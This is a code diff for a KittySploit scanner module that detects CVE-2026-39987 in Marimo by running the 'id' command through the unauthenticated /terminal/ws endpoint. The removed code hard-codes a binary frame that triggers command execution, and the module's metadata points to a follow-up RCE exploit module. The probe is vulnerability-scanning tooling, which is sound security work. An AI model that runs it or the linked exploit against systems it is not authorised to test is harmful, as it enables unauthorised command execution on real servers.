@@ -1,24 +1,22 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
+"""CVE-2026-39987 — Marimo unauthenticated /terminal/ws PTY detection."""
 
 import re
 
 from kittysploit import *
-from lib.protocols.websocket.websocket_client import (
-    WebsocketTimeoutException,
-    Websocket_client,
-)
+from lib.protocols.http.http_client import Http_client
+from lib.protocols.http.marimo import Marimo
 
-VULN_PATTERN = re.compile(r"uid=\d+\([^)]+\)")
+_VULN_ID = re.compile(r"uid=\d+")
 
-class Module(Scanner, Websocket_client):
 
+class Module(Scanner, Http_client, Marimo):
     __info__ = {
         "name": "Marimo pre-auth terminal WebSocket RCE detection",
         "description": (
-            "Detects potential exposure to CVE-2026-39987 by verifying whether the "
-            "Marimo terminal WebSocket endpoint can be reached pre-authentication and "
-            "returns command execution output."
+            "Detects CVE-2026-39987 by executing a probe command through Marimo "
+            "/terminal/ws without authentication."
         ),
         "author": ["KittySploit Team"],
         "severity": "critical",
@@ -30,77 +28,55 @@ class Module(Scanner, Websocket_client):
         ],
         "cve": "CVE-2026-39987",
         "tags": ["web", "scanner", "marimo", "websocket", "rce", "cve-2026-39987"],
-    'agent': {
-        'risk': 'active',
-        'effects': ['network_probe'],
-        'expected_requests': 2,
-        'reversible': True,
-        'approval_required': False,
-        'produces': ['tech_hints', 'risk_signals', 'endpoints'],
-        'cost': 1.0,
-        'noise': 0.5,
-        'value': 1.0,
-        'requires':         {'min_endpoints': 0,
-         'min_params': 0,
-         'tech_hints_any': [],
-         'tech_hints_all': [],
-         'specializations_any': [],
-         'risk_signals_any': [],
-         'auth_session': False,
-         'capabilities_any': [],
-         'capabilities_all': [],
-         'confidence_min': {},
-         'confidence_min_any': {},
-         'endpoint_pattern_any': [],
-         'param_any': [],
-         'api_surface_ready': False},
-        'chain':         {'produces_capabilities': [{'capability': 'rce', 'from_detail': ''}],
-         'consumes_capabilities': [],
-         'option_bindings': {},
-         'suggested_followups': []},
-    },
+        "agent": {
+            "risk": "active",
+            "effects": ["network_probe"],
+            "expected_requests": 3,
+            "reversible": True,
+            "approval_required": False,
+            "produces": ["tech_hints", "risk_signals", "endpoints"],
+            "chain": {
+                "suggested_followups": [
+                    "exploits/multi/http/marimo_cve_2026_39987_rce",
+                ],
+            },
+        },
     }
 
-    path = OptString("/terminal/ws", "Target WebSocket endpoint path", True)
-
-    def _probe_terminal_socket(self) -> str:
-        # Pre-built binary frame observed to trigger an `id` response in vulnerable setups.
-        payload = bytes.fromhex("818337fa1e2d5e9e14")
-        output = b""
-
-        self.ws_connect()
-        self.ws_send(payload, opcode="binary")
-
-        for _ in range(5):
-            try:
-                chunk = self.ws_recv()
-            except WebsocketTimeoutException:
-                break
-
-            if not chunk:
-                continue
-            output += chunk if isinstance(chunk, bytes) else chunk.encode()
-            if b"uid=" in output:
-                break
-
-        return output.decode(errors="ignore")
+    port = OptPort(Marimo.DEFAULT_PORT, "Marimo listen port", required=True)
+    ssl = OptBool(False, "Use WSS when the target speaks TLS", required=False)
+    path = OptString(Marimo.TERMINAL_WS, "Terminal WebSocket path", required=False)
+    base_path = OptString("/", "HTTP base path for fingerprint", required=False)
 
     def run(self):
+        version = self.marimo_http_version()
+        if version and not self.version_lt(version, self.PATCHED_VERSION):
+            return False
+
+        if not self.marimo_detected():
+            return False
+
         try:
-            output = self._probe_terminal_socket()
-            if VULN_PATTERN.search(output):
-                self.set_info(
-                    severity="critical",
-                    cve="CVE-2026-39987",
-                    reason="Unauthenticated terminal WebSocket returns command execution output",
-                    endpoint=self.path,
-                    evidence="uid=... pattern observed in WebSocket response",
-                    service="marimo",
-                )
-                return True
+            ok, output = self.marimo_probe("id")
         except Exception:
             return False
-        finally:
-            self.ws_close()
 
-        return False
+        if not ok and not _VULN_ID.search(output or ""):
+            return False
+
+        evidence = ""
+        for line in (output or "").splitlines():
+            if _VULN_ID.search(line):
+                evidence = line.strip()[:240]
+                break
+
+        self.set_info(
+            severity="critical",
+            cve="CVE-2026-39987",
+            reason="Unauthenticated /terminal/ws executes shell commands",
+            endpoint=self.marimo_ws_path(),
+            version=version or "unknown",
+            evidence=evidence or "id probe succeeded",
+            service="marimo",
+        )
+        return True
